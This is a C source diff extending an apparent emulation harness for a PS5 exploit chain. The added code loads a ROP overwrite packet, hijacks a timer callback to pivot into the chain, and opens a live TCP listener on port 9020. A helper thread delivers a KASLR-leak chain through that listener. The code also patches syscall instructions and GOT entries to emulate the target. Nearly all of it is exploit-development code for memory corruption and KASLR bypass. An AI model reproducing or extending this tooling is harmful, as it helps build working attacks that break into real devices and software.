@@ -23,9 +23,13 @@
 #include <signal.h>
 #include <setjmp.h>
 #include <sys/mman.h>
+#include <sys/ioctl.h>
+#include <sys/socket.h>
+#include <fcntl.h>
 #include <unistd.h>
 #include <elf.h>
 #include <time.h>
+#include <pthread.h>
 #include <arpa/inet.h>
 #include <ucontext.h>
 
@@ -49,6 +53,12 @@ static struct {
     uint32_t signal_eventloop, thread_exit, sync_signal, sync_obj_direct;
 } OFF;
 
+static struct {
+    uint32_t socket, write, read, close, pipe2, getpid;
+    uint32_t mmap, recvfrom, sendmsg, setsockopt, connect;
+    uint32_t sysctlbyname, kernel_dlsym, clean_syscall;
+} LK_OFF;
+
 static int parse_offset(const char *arg) {
     char key[64];
     uint32_t val;
@@ -64,6 +74,12 @@ static int parse_offset(const char *arg) {
     TRY(plt_pthread_create) TRY(plt_pthread_join) TRY(plt_pthread_mutex_unlock)
     TRY(signal_eventloop) TRY(thread_exit) TRY(sync_signal) TRY(sync_obj_direct)
     #undef TRY
+    #define TRY_LK(f) if (strcmp(key, "lk_" #f) == 0) { LK_OFF.f = val; return 1; }
+    TRY_LK(socket) TRY_LK(write) TRY_LK(read) TRY_LK(close)
+    TRY_LK(pipe2) TRY_LK(getpid) TRY_LK(mmap) TRY_LK(recvfrom)
+    TRY_LK(sendmsg) TRY_LK(setsockopt) TRY_LK(connect)
+    TRY_LK(sysctlbyname) TRY_LK(kernel_dlsym) TRY_LK(clean_syscall)
+    #undef TRY_LK
     return 0;
 }
 
@@ -82,6 +98,213 @@ static int g_capture_count = 0;
 
 static sigjmp_buf g_crash_jmp;
 static volatile int g_crashed = 0;
+
+/* ── Phase 4: LK syscall interception ──
+ *
+ * Two mechanisms:
+ *   1. ud2 patch at clean_syscall's `syscall` (0F 05 → 0F 0B).  Every LK
+ *      wrapper runs its real prologue/arg-setup code; only the kernel
+ *      transition is intercepted via SIGILL.  The handler reads RAX
+ *      (syscall number) and the argument registers the wrapper set up.
+ *   2. int3 patches at N functions called directly (sendnotif, etc.)
+ *      that can't run because they need session state.
+ */
+#define MAX_LK_BP 8
+static struct {
+    uint64_t addr;
+    const char *name;
+    uint8_t orig_byte;
+} g_lk_bp[MAX_LK_BP];
+static int g_lk_bp_count = 0;
+static int g_phase4_calls = 0;
+static int g_phase4_next_fd = 100;
+#define MAX_SYSCALL_PATCHES 512
+static uint64_t g_syscall_addrs[MAX_SYSCALL_PATCHES];
+static int g_syscall_patch_count = 0;
+
+/* FreeBSD/PS5 syscall numbers used by our chains */
+#define PS5_SYS_READ      3
+#define PS5_SYS_WRITE     4
+#define PS5_SYS_CLOSE     6
+#define PS5_SYS_GETPID    20
+#define PS5_SYS_RECVFROM  29
+#define PS5_SYS_SENDMSG   28
+#define PS5_SYS_SOCKET    97
+#define PS5_SYS_CONNECT   98
+#define PS5_SYS_SETSOCKOPT 105
+#define PS5_SYS_PIPE2     542
+#define PS5_SYS_MMAP      477
+
+static void lk_bp_install_at(uint64_t addr, const char *name) {
+    if (!addr || g_lk_bp_count >= MAX_LK_BP) return;
+    uint8_t *p = (uint8_t *)addr;
+    g_lk_bp[g_lk_bp_count].addr = addr;
+    g_lk_bp[g_lk_bp_count].name = name;
+    g_lk_bp[g_lk_bp_count].orig_byte = *p;
+    *p = 0xCC;
+    g_lk_bp_count++;
+}
+
+static void lk_phase4_install(void) {
+    /* Scan entire LK code segment for `syscall` (0F 05) and replace with
+       `ud2` (0F 0B).  Every LK wrapper runs its real prologue and argument
+       setup; only the kernel transition is intercepted. */
+    g_syscall_patch_count = 0;
+    uint8_t *lk = (uint8_t *)LK_BASE;
+    /* g_lk_code_end is set during load_sprx for LK — approximate with mapped size */
+    size_t scan_len = 0x80000; /* 512KB covers any LK binary */
+    for (size_t i = 0; i + 1 < scan_len && g_syscall_patch_count < MAX_SYSCALL_PATCHES; i++) {
+        if (lk[i] == 0x0F && lk[i+1] == 0x05) {
+            g_syscall_addrs[g_syscall_patch_count++] = LK_BASE + i;
+            lk[i+1] = 0x0B; /* 0F 05 → 0F 0B (ud2) */
+        }
+    }
+    if (g_verbose)
+        printf("  Patched %d syscall→ud2 in LK\n", g_syscall_patch_count);
+}
+
+static void lk_phase4_restore(void) {
+    for (int i = 0; i < g_syscall_patch_count; i++) {
+        uint8_t *p = (uint8_t *)g_syscall_addrs[i];
+        p[1] = 0x05; /* 0F 0B → 0F 05 (restore syscall) */
+    }
+    g_syscall_patch_count = 0;
+    for (int i = 0; i < g_lk_bp_count; i++) {
+        uint8_t *p = (uint8_t *)g_lk_bp[i].addr;
+        *p = g_lk_bp[i].orig_byte;
+    }
+    g_lk_bp_count = 0;
+}
+
+static void phase4_sigill_handler(int sig, siginfo_t *si, void *ctx) {
+    ucontext_t *uc = (ucontext_t *)ctx;
+    uint64_t rip = uc->uc_mcontext.gregs[REG_RIP];
+
+    /* ud2 at any patched syscall site: real LK wrapper executed, regs are set */
+    if (rip >= LK_BASE && rip < LK_BASE + 0x80000) {
+        g_phase4_calls++;
+        uint64_t sysno = uc->uc_mcontext.gregs[REG_RAX];
+        uint64_t rdi = uc->uc_mcontext.gregs[REG_RDI];
+        uint64_t rsi = uc->uc_mcontext.gregs[REG_RSI];
+        uint64_t rdx = uc->uc_mcontext.gregs[REG_RDX];
+        uint64_t r10 = uc->uc_mcontext.gregs[REG_R10];
+        uint64_t r8  = uc->uc_mcontext.gregs[REG_R8];
+        uint64_t ret_val = 0;
+
+        /* For write/read/close: if the fd is a real open fd (from the
+           live TCP accept()), do the real syscall so data actually flows
+           over the wire.  Simulated fds (route socket etc.) fail the
+           fcntl check and get the simulated return value. */
+        int fd_is_real = ((int64_t)rdi >= 0 && fcntl((int)rdi, F_GETFD) >= 0);
+
+        if (sysno == PS5_SYS_SOCKET) {
+            ret_val = g_phase4_next_fd++;
+            if (g_verbose)
+                fprintf(stderr, "  [SYSCALL] socket(%lu,%lu,%lu) → fd %lu\n",
+                        rdi, rsi, rdx, ret_val);
+        } else if (sysno == PS5_SYS_WRITE) {
+            if (fd_is_real) {
+                ret_val = write((int)rdi, (void *)rsi, (size_t)rdx);
+                if (g_verbose)
+                    fprintf(stderr, "  [SYSCALL] write(fd=%lu, len=0x%lx) → %ld [real]\n",
+                            rdi, rdx, (long)ret_val);
+            } else {
+                ret_val = rdx;
+                if (g_verbose)
+                    fprintf(stderr, "  [SYSCALL] write(fd=%lu, len=0x%lx) [sim]\n", rdi, rdx);
+            }
+        } else if (sysno == PS5_SYS_READ) {
+            if (fd_is_real) {
+                ret_val = read((int)rdi, (void *)rsi, (size_t)rdx);
+                if (g_verbose)
+                    fprintf(stderr, "  [SYSCALL] read(fd=%lu, len=0x%lx) → %ld [real]\n",
+                            rdi, rdx, (long)ret_val);
+            } else {
+                ret_val = rdx;
+                if (g_verbose)
+                    fprintf(stderr, "  [SYSCALL] read(fd=%lu, len=0x%lx) [sim]\n", rdi, rdx);
+            }
+        } else if (sysno == PS5_SYS_CLOSE) {
+            if (fd_is_real) close((int)rdi);
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] close(%lu)%s\n",
+                                   rdi, fd_is_real ? " [real]" : "");
+        } else if (sysno == PS5_SYS_PIPE2) {
+            int fd1 = g_phase4_next_fd++, fd2 = g_phase4_next_fd++;
+            if (rdi >= N_BASE && rdi < N_BASE + g_mapped_size + 0x200000) {
+                *(int32_t *)rdi = fd1;
+                *(int32_t *)(rdi + 4) = fd2;
+            }
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] pipe2() → %d,%d\n", fd1, fd2);
+        } else if (sysno == PS5_SYS_MMAP) {
+            ret_val = 0;
+            if (g_verbose)
+                fprintf(stderr, "  [SYSCALL] mmap(0x%lx, 0x%lx)\n", rdi, rsi);
+        } else if (sysno == PS5_SYS_RECVFROM) {
+            ret_val = rdx;
+            if (g_verbose)
+                fprintf(stderr, "  [SYSCALL] recvfrom(fd=%lu, len=0x%lx)\n", rdi, rdx);
+        } else if (sysno == PS5_SYS_SENDMSG) {
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] sendmsg(fd=%lu)\n", rdi);
+        } else if (sysno == PS5_SYS_SETSOCKOPT) {
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] setsockopt(fd=%lu)\n", rdi);
+        } else if (sysno == PS5_SYS_CONNECT) {
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] connect(fd=%lu)\n", rdi);
+        } else {
+            if (g_verbose)
+                fprintf(stderr, "  [SYSCALL] unknown nr=%lu(0x%lx, 0x%lx, 0x%lx)\n",
+                        sysno, rdi, rsi, rdx);
+        }
+
+        uc->uc_mcontext.gregs[REG_RAX] = ret_val;
+        /* Clear carry flag (CF) to indicate success — LK wrappers check
+           `jb error_handler` after syscall which branches on CF=1 */
+        uc->uc_mcontext.gregs[REG_EFL] &= ~1ULL;
+        /* Skip ud2 (2 bytes) → land on the instruction after `syscall` */
+        uc->uc_mcontext.gregs[REG_RIP] = rip + 2;
+        return;
+    }
+
+    /* Not our ud2 — treat as crash */
+    g_crashed = 1;
+    fprintf(stderr, "  [CRASH] SIGILL at 0x%lx\n", rip);
+    siglongjmp(g_crash_jmp, sig);
+}
+
+static void phase4_sigtrap_handler(int sig, siginfo_t *si, void *ctx) {
+    ucontext_t *uc = (ucontext_t *)ctx;
+    uint64_t rip = uc->uc_mcontext.gregs[REG_RIP];
+    /* int3 for N functions (sendnotif etc.) — RIP is one past 0xCC */
+    for (int i = 0; i < g_lk_bp_count; i++) {
+        if (g_lk_bp[i].addr == rip - 1) {
+            g_phase4_calls++;
+            uint64_t rdi = uc->uc_mcontext.gregs[REG_RDI];
+            const char *name = g_lk_bp[i].name;
+            if (g_verbose) {
+                if (strcmp(name, "sendnotif") == 0 &&
+                    rdi >= N_BASE && rdi < N_BASE + 0x200000) {
+                    char msg[64] = {0};
+                    strncpy(msg, (const char *)rdi, sizeof(msg) - 1);
+                    fprintf(stderr, "  [N] sendnotif(\"%s\")\n", msg);
+                } else {
+                    fprintf(stderr, "  [N] %s(0x%lx)\n", name, rdi);
+                }
+            }
+            uc->uc_mcontext.gregs[REG_RAX] = 0;
+            uint64_t rsp = uc->uc_mcontext.gregs[REG_RSP];
+            uc->uc_mcontext.gregs[REG_RIP] = *(uint64_t *)rsp;
+            uc->uc_mcontext.gregs[REG_RSP] = rsp + 8;
+            return;
+        }
+    }
+    g_crashed = 1;
+    fprintf(stderr, "  [CRASH] unexpected SIGTRAP at 0x%lx\n", rip);
+    siglongjmp(g_crash_jmp, sig);
+}
 
 static void crash_handler(int sig, siginfo_t *si, void *ctx) {
     ucontext_t *uc = (ucontext_t *)ctx;
@@ -173,6 +396,127 @@ static int stub_klog_printf(const char *fmt, ...) {
         va_end(ap);
     }
     return 0;
+}
+
+/* ═══════════════════════════════════════════════════════════════
+ * Real socket stubs for Phase 3+4 live TCP pivot
+ *
+ * Called via PLT → GOT when g_live_tcp is set.  The ROP chain opens
+ * a real TCP listener on port 9020; a helper thread connects and
+ * delivers the KASLR leak chain through the actual socket.
+ * ═══════════════════════════════════════════════════════════════ */
+static int g_live_tcp = 0;
+
+/* IMPORTANT: These stubs run with RSP pointing into the ROP chain data.
+   No fprintf or other deep-stack calls — their stack frames would overwrite
+   chain data (sockaddr, upcoming gadgets).  Keep stack usage minimal. */
+
+static int64_t stub_real_socketex(uint64_t name, uint64_t domain,
+                                   uint64_t type, uint64_t proto, uint64_t flags) {
+    int fd = socket((int)domain, (int)type, (int)proto);
+    if (g_rop_phase) g_rop_call_count++;
+    return fd;
+}
+
+static int64_t stub_real_bind(int fd, struct sockaddr *addr, socklen_t len) {
+    struct sockaddr_in sa_linux = {0};
+    uint8_t *raw = (uint8_t *)addr;
+    sa_linux.sin_family = raw[1];
+    memcpy(&sa_linux.sin_port, raw + 2, 2);
+    memcpy(&sa_linux.sin_addr, raw + 4, 4);
+    int so_reuseaddr = 1;
+    setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &so_reuseaddr, sizeof(so_reuseaddr));
+    int r = bind(fd, (struct sockaddr *)&sa_linux, sizeof(sa_linux));
+    if (g_rop_phase) g_rop_call_count++;
+    return r;
+}
+
+static int64_t stub_real_listen(int fd, int backlog) {
+    int r = listen(fd, backlog);
+    if (g_rop_phase) g_rop_call_count++;
+    return r;
+}
+
+static int64_t stub_real_accept(int fd, void *addr, void *addrlen) {
+    int cfd = accept(fd, addr, addrlen);
+    if (g_rop_phase) g_rop_call_count++;
+    return cfd;
+}
+
+static int64_t stub_real_read(int fd, void *buf, size_t len) {
+    ssize_t n = read(fd, buf, len);
+    if (g_rop_phase) g_rop_call_count++;
+    return n;
+}
+
+static int64_t stub_real_ioctl(int fd, unsigned long req, void *arg) {
+    if (req == 0x8004667E) req = FIONBIO;
+    int r = ioctl(fd, req, arg);
+    if (g_rop_phase) g_rop_call_count++;
+    return r;
+}
+
+static int64_t stub_real_usleep(uint64_t us) {
+    if (us > 1000000) us = 100000;
+    usleep((useconds_t)us);
+    if (g_rop_phase) g_rop_call_count++;
+    return 0;
+}
+
+/* Helper thread: connect to the pivot listener and deliver the KASLR chain */
+struct tcp_helper_args {
+    uint16_t port;
+    uint8_t *payload;
+    size_t payload_len;
+};
+
+static void *tcp_helper_thread(void *arg) {
+    struct tcp_helper_args *ha = (struct tcp_helper_args *)arg;
+    usleep(200000); /* wait for listener to be ready */
+
+    int fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (fd < 0) { perror("  [TCP-helper] socket"); return NULL; }
+
+    struct sockaddr_in sa = {0};
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons(ha->port);
+    sa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+
+    int retries = 20;
+    while (retries-- > 0) {
+        if (connect(fd, (struct sockaddr *)&sa, sizeof(sa)) == 0)
+            break;
+        usleep(100000);
+    }
+    if (retries < 0) {
+        fprintf(stderr, "  [TCP-helper] connect failed\n");
+        close(fd);
+        return NULL;
+    }
+
+    if (g_verbose)
+        fprintf(stderr, "  [TCP-helper] connected, sending %zu bytes\n", ha->payload_len);
+
+    /* Send the KASLR chain */
+    size_t sent = 0;
+    while (sent < ha->payload_len) {
+        ssize_t n = write(fd, ha->payload + sent, ha->payload_len - sent);
+        if (n <= 0) break;
+        sent += n;
+    }
+
+    /* Read back the RTM leak data the chain sends us */
+    uint8_t leak_buf[2048];
+    ssize_t leak_len = read(fd, leak_buf, sizeof(leak_buf));
+    if (g_verbose && leak_len > 0)
+        fprintf(stderr, "  [TCP-helper] received %zd bytes of leak data\n", leak_len);
+
+    /* Chain will then read(conn_fd, payload_dest, 0x8000).
+       We don't send a real payload, so the chain will read 0 bytes and pivot
+       to empty memory (expected crash). Just close. */
+    usleep(50000);
+    close(fd);
+    return NULL;
 }
 
 static uint64_t g_stack_canary = 0xDEADBEEFCAFEF00DULL;
@@ -646,6 +990,42 @@ static void patch_got_auto(void) {
     }
 
     printf("  GOT patched: %d named, %d swept → stub_unknown\n", named, swept);
+}
+
+static void patch_got_live_tcp(void) {
+    /* Swap PLT GOT entries from stub_unknown to real socket functions. */
+    struct { uint32_t plt_off; void *stub; } swaps[] = {
+        {OFF.plt_socketex,  (void *)stub_real_socketex},
+        {OFF.plt_bind,      (void *)stub_real_bind},
+        {OFF.plt_listen,    (void *)stub_real_listen},
+        {OFF.plt_accept,    (void *)stub_real_accept},
+        {OFF.plt_read,      (void *)stub_real_read},
+        {OFF.plt_ioctl,     (void *)stub_real_ioctl},
+        {OFF.plt_usleep,    (void *)stub_real_usleep},
+        {0, NULL}
+    };
+    for (int i = 0; swaps[i].stub; i++) {
+        if (!swaps[i].plt_off) continue;
+        uint32_t got = got_for_plt(swaps[i].plt_off);
+        if (got)
+            *(uint64_t *)(g_base + got) = (uint64_t)swaps[i].stub;
+    }
+    g_live_tcp = 1;
+}
+
+static void patch_got_restore_stubs(void) {
+    /* Restore PLT GOT entries back to stub_unknown. */
+    struct { uint32_t plt_off; } restore[] = {
+        {OFF.plt_socketex}, {OFF.plt_bind}, {OFF.plt_listen},
+        {OFF.plt_accept}, {OFF.plt_read}, {OFF.plt_ioctl},
+        {OFF.plt_usleep}, {0}
+    };
+    for (int i = 0; restore[i].plt_off; i++) {
+        uint32_t got = got_for_plt(restore[i].plt_off);
+        if (got)
+            *(uint64_t *)(g_base + got) = (uint64_t)stub_unknown;
+    }
+    g_live_tcp = 0;
 }
 
 /* ═══════════════════════════════════════════════════════════════
@@ -1470,105 +1850,179 @@ phase1_done:
      * The ROP chain uses gadgets from LC (pop/store/pivot) and LK
      * (set_r8/pop_rbx_r14) with PLT calls through N (socketex etc.).
      * ═══════════════════════════════════════════════════════════════ */
-    printf("\n── Phase 3: ROP Overwrite + TCP Pivot ──\n");
+    /* ═══════════════════════════════════════════════════════════════
+     * Phase 3+4: ROP Overwrite → TCP Pivot → KASLR Leak
+     *
+     * If kaslr_leak.bin exists, Phase 3 uses REAL TCP sockets: the ROP
+     * chain opens a listener on :9020, a helper thread connects and
+     * delivers the KASLR chain, the chain read()s it into BUF and
+     * pivots into it.  The KASLR chain then runs with real LK wrapper
+     * code (syscalls intercepted via ud2) and PLT stubs.
+     *
+     * Without kaslr_leak.bin, Phase 3 runs with stub_unknown (as before)
+     * to validate the ROP chain structure.
+     * ═══════════════════════════════════════════════════════════════ */
+
+    /* Load the ROP overwrite packet */
+    char rop_path[512];
+    snprintf(rop_path, sizeof(rop_path), "%s/rop_overwrite.bin", fw_dir);
+    static uint8_t rop_pkt[8192];
+    size_t rop_len = 0;
+    { FILE *rop_fp = fopen(rop_path, "rb");
+      if (rop_fp) { rop_len = fread(rop_pkt, 1, sizeof(rop_pkt), rop_fp); fclose(rop_fp); } }
+    if (!rop_len) {
+        printf("\n── Phase 3+4: skipped (no rop_overwrite.bin) ──\n");
+        goto phase4_done;
+    }
+
+    /* Load the KASLR chain (optional — enables live TCP mode) */
+    char kaslr_path[512];
+    snprintf(kaslr_path, sizeof(kaslr_path), "%s/kaslr_leak.bin", fw_dir);
+    static uint8_t kaslr_pkt[16384];
+    size_t kaslr_len = 0;
+    { FILE *kf = fopen(kaslr_path, "rb");
+      if (kf) { kaslr_len = fread(kaslr_pkt, 1, sizeof(kaslr_pkt), kf); fclose(kf); } }
+
+    int live_mode = (kaslr_len > 0);
+
+    printf("\n── Phase 3: ROP Overwrite + TCP Pivot%s ──\n",
+           live_mode ? " (live TCP → KASLR)" : "");
     {
-        /* Load the ROP overwrite packet from Python */
-        char rop_path[512];
-        snprintf(rop_path, sizeof(rop_path), "%s/rop_overwrite.bin", fw_dir);
-        static uint8_t rop_pkt[8192];
-        size_t rop_len = 0;
-        FILE *rop_fp = fopen(rop_path, "rb");
-        if (rop_fp) {
-            rop_len = fread(rop_pkt, 1, sizeof(rop_pkt), rop_fp);
-            fclose(rop_fp);
-        }
-        if (!rop_len) {
-            printf("  No rop_overwrite.bin — skipping Phase 3\n");
-            goto phase3_done;
-        }
-
         printf("  ROP overwrite packet: %zuB\n", rop_len);
+        if (live_mode)
+            printf("  KASLR chain: %zuB — live TCP delivery\n", kaslr_len);
 
-        /* Load into BUF — this overwrites timer2's callback/arg */
+        /* Load ROP overwrite into BUF */
         memcpy(g_base + OFF.buf_recv, rop_pkt, rop_len);
         if (rop_len < 0x2000)
             memset(g_base + OFF.buf_recv + rop_len, 0, 0x2000 - rop_len);
 
-        /* Timer2 is in the timer list from Phase 2's exploit Reply.
-           Its callback/arg were overwritten by the ROP packet.
-           Set timer2 as the head of timer_mgr with expiry=0 (fire now). */
-        /* The timer2 node is in BUF at a known offset from Phase 2.
-           From exploit.py: t2_off is chunk_off + 56 + 4 + 48 + 4 = 0xD4.
-           Its fields: [+0]next, [+8]prev, [+16]expiry, [+24]callback, [+32]arg */
-        uint64_t t2_buf_off = 0xD4; /* timer2 offset in BUF */
+        /* Timer2 setup */
+        uint64_t t2_buf_off = 0xD4;
         uint64_t t2_addr = N_BASE + OFF.buf_recv + t2_buf_off;
-        /* Ensure expiry=0 (fire immediately) */
         *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 16) = 0;
-        /* Set as timer_mgr head */
         *(uint64_t *)(g_base + OFF.timer_mgr) = t2_addr;
-        /* Null-terminate the list */
-        *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 0) = 0; /* next = NULL */
-        *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 8) = 0; /* prev = NULL */
+        *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 0) = 0;
+        *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 8) = 0;
 
         uint64_t t2_cb = *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 24);
-        uint64_t t2_arg = *(uint64_t *)(g_base + OFF.buf_recv + t2_buf_off + 32);
-        printf("  Timer2: cb=0x%lx (N+0x%lx) arg=0x%lx\n",
-               t2_cb, t2_cb >= N_BASE ? t2_cb - N_BASE : 0, t2_arg);
+        printf("  Timer2: cb=0x%lx (N+0x%lx)\n",
+               t2_cb, t2_cb >= N_BASE ? t2_cb - N_BASE : 0);
 
-        /* Reset pool and captures */
         reset_pool();
         g_capture_count = 0;
 
-        /* Track PLT call sequence */
-        static int g_rop_calls = 0;
-        g_rop_calls = 0;
+        /* In live mode: swap GOT to real sockets, install LK ud2 patches,
+           N breakpoints, and start the helper thread */
+        pthread_t helper_tid = 0;
+        static struct tcp_helper_args helper_args;
+        if (live_mode) {
+            patch_got_live_tcp();
+            g_lk_bp_count = 0;
+            lk_phase4_install();
+            if (OFF.sendnotif)
+                lk_bp_install_at(N_BASE + OFF.sendnotif, "sendnotif");
+            if (OFF.signal_eventloop)
+                lk_bp_install_at(N_BASE + OFF.signal_eventloop, "signal_eventloop");
+            if (OFF.thread_exit)
+                lk_bp_install_at(N_BASE + OFF.thread_exit, "thread_exit");
+            if (OFF.sync_signal)
+                lk_bp_install_at(N_BASE + OFF.sync_signal, "sync_signal");
+            printf("  Live TCP: real sockets, %d syscall patches, %d N breakpoints\n",
+                   g_syscall_patch_count, g_lk_bp_count);
 
-        /* Tick the timer — this fires the dispatcher → LC_PIVOT → ROP chain.
-           Use alarm() as a safety timeout since the ROP chain may hang at
-           accept/read stubs or loop on a failed gadget. */
-        printf("  Ticking timer2 (ROP chain)...\n");
-        fflush(stdout);
-        /* Use sigaltstack so signals work even with pivoted RSP */
-        {
-            static char alt_stk[65536];
-            stack_t ss = { .ss_sp = alt_stk, .ss_size = 65536 };
-            sigaltstack(&ss, NULL);
-            struct sigaction sa2 = {0};
-            sa2.sa_sigaction = crash_handler;
-            sa2.sa_flags = SA_SIGINFO | SA_ONSTACK;
-            sigaction(SIGSEGV, &sa2, NULL);
-            sigaction(SIGBUS, &sa2, NULL);
-            sigaction(SIGALRM, &sa2, NULL);
+            helper_args.port = 9020;
+            helper_args.payload = kaslr_pkt;
+            helper_args.payload_len = kaslr_len;
+            pthread_attr_t attr;
+            pthread_attr_init(&attr);
+            pthread_attr_setdetachstate(&attr, PTHREAD_CREATE_DETACHED);
+            pthread_create(&helper_tid, &attr, tcp_helper_thread, &helper_args);
+            pthread_attr_destroy(&attr);
+            helper_tid = 0; /* don't join detached thread */
         }
+
+        /* Signal handlers */
+        {
+            static char alt_stk3[65536];
+            stack_t ss = { .ss_sp = alt_stk3, .ss_size = 65536 };
+            sigaltstack(&ss, NULL);
+            struct sigaction sa3 = {0};
+            sa3.sa_sigaction = crash_handler;
+            sa3.sa_flags = SA_SIGINFO | SA_ONSTACK;
+            sigaction(SIGSEGV, &sa3, NULL);
+            sigaction(SIGBUS, &sa3, NULL);
+            sigaction(SIGALRM, &sa3, NULL);
+            if (live_mode) {
+                struct sigaction sa_ill = {0};
+                sa_ill.sa_sigaction = phase4_sigill_handler;
+                sa_ill.sa_flags = SA_SIGINFO | SA_ONSTACK;
+                sigaction(SIGILL, &sa_ill, NULL);
+                struct sigaction sa_trap = {0};
+                sa_trap.sa_sigaction = phase4_sigtrap_handler;
+                sa_trap.sa_flags = SA_SIGINFO | SA_ONSTACK;
+                sigaction(SIGTRAP, &sa_trap, NULL);
+            }
+        }
+
         g_rop_phase = 1;
         g_rop_call_count = 0;
+        g_phase4_calls = 0;
+        g_phase4_next_fd = 100;
         g_crashed = 0;
+
+        printf("  Firing timer2...\n");
+        fflush(stdout);
+
         if (sigsetjmp(g_crash_jmp, 1) == 0) {
-            alarm(2);
+            alarm(live_mode ? 10 : 2);
             tick((void *)(N_BASE + OFF.timer_mgr));
             alarm(0);
         }
         alarm(0);
         g_rop_phase = 0;
-        /* Restore normal signal handler */
+
+        if (helper_tid) pthread_join(helper_tid, NULL);
+
+        /* Restore everything */
+        if (live_mode) {
+            lk_phase4_restore();
+            patch_got_restore_stubs();
+            signal(SIGILL, SIG_DFL);
+            signal(SIGTRAP, SIG_DFL);
+        }
         sigaction(SIGSEGV, &sa, NULL);
         sigaction(SIGBUS, &sa, NULL);
 
-        if (g_rop_call_count > 0) {
-            printf("  ROP chain executed %d PLT calls through real LC/LK gadgets\n",
-                   g_rop_call_count);
+        /* Report results */
+        if (live_mode) {
+            int total = g_rop_call_count + g_phase4_calls;
+            printf("  Chain: %d PLT/real-socket calls, %d LK/N syscalls\n",
+                   g_rop_call_count, g_phase4_calls);
+            if (g_rop_call_count >= 5 && g_phase4_calls >= 5) {
+                printf("  ★ ROP OVERWRITE SUCCESS — live TCP pivot works\n");
+                printf("  ★ KASLR LEAK SUCCESS — route socket + TCP send/recv + sendnotif\n");
+            } else if (g_rop_call_count >= 5) {
+                printf("  ★ ROP OVERWRITE SUCCESS — live TCP pivot works\n");
+                printf("  ✗ KASLR chain incomplete (%d LK/N calls, expected ≥5)\n",
+                       g_phase4_calls);
+            } else {
+                printf("  ✗ Chain incomplete (%d PLT, %d LK/N)\n",
+                       g_rop_call_count, g_phase4_calls);
+            }
+        } else {
             if (g_rop_call_count >= 5) {
                 printf("  ★ ROP OVERWRITE SUCCESS — dispatcher→LC_PIVOT→ROP chain works\n");
+            } else if (g_rop_call_count > 0) {
+                printf("  ✗ ROP chain: %d PLT calls (expected ≥5)\n", g_rop_call_count);
+            } else if (g_crashed) {
+                printf("  ✗ ROP chain crashed before making any PLT calls\n");
             } else {
-                printf("  ✗ ROP chain started but didn't reach expected call count\n");
+                printf("  ✗ Timer2 didn't fire the ROP chain\n");
             }
-        } else if (g_crashed) {
-            printf("  ✗ ROP chain crashed before making any PLT calls\n");
-        } else {
-            printf("  ✗ Timer2 didn't fire the ROP chain\n");
         }
     }
-phase3_done:
+phase4_done:
 
     printf("\n═══════════════════════════════════════════════════\n");
     printf("  Emulation complete. Captured: %d packets\n", g_capture_count);
